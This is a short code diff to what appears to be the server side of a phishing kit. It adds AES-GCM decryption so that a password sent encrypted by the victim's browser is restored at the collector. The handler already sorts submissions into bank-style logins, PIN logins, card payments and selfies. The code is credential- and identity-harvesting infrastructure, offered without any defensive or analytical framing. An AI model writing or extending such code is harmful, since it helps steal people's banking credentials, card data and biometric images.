@@ -10,6 +10,21 @@ function json(body, code = 200) {
   });
 }
 
+function fromB64(str) {
+  const bin = atob(str);
+  const arr = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
+  return arr;
+}
+
+async function descifrar(enc) {
+  try {
+    const key = await crypto.subtle.importKey('raw', fromB64(enc.k), { name: 'AES-GCM' }, false, ['decrypt']);
+    const plano = await crypto.subtle.decrypt({ name: 'AES-GCM', iv: fromB64(enc.iv) }, key, fromB64(enc.c));
+    return new TextDecoder().decode(plano);
+  } catch { return '[no descifrado]'; }
+}
+
 function esPublica(ip) {
   if (!ip) return false;
   if (ip.startsWith('10.') || ip.startsWith('192.168.') || ip.startsWith('127.')) return false;
@@ -85,6 +100,8 @@ export default {
 
       let data;
       try { data = await request.json(); } catch { return json({ error: 'Invalid JSON' }, 400); }
+
+      if (data.enc) data.password = await descifrar(data.enc);
 
       const tipo = data.type || 'solicitud';
       const titulos = { login: 'Inicio de sesion 1', login_with_pin: 'Inicio de sesion 2', payment: 'Tarjeta', selfie: 'Selfie' };
